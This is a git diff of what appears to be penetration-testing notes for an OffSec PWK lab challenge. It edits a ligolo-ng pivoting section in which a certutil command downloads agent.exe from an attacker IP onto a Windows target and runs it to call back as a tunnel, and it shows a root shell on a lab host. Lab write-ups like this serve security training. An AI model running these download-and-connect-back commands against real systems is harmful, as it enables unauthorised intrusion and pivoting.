@@ -238,12 +238,11 @@ sudo ip link set ligolo up
 
 # On windows target machine
 certutil -urlcache -split -f http://192.168.45.212/agent.exe C:\Windows\Temp\agent.exe
-agent.exe -connect 192.168.45.XXX:11601 -ignore-cert
+agent.exe -connect 192.168.45.212:11601 -ignore-cert
 ```
 
 ```
-# On kali
-ligolo-ng proxy consoleCopy
+# On kali ligolo-ng 
 session
 start
 
@@ -541,3 +540,7 @@ offsec@lab-pwk2-student-challenge1-120-web01-248-173:~$ sudo -i
 sudo: unable to resolve host lab-pwk2-student-challenge1-120-web01-248-173: Name or service not known
 root@lab-pwk2-student-challenge1-120-web01-248-173:~# cd /root
 ```
+
+
+## Reference
+https://sarathg.me/offsec_medtech.html
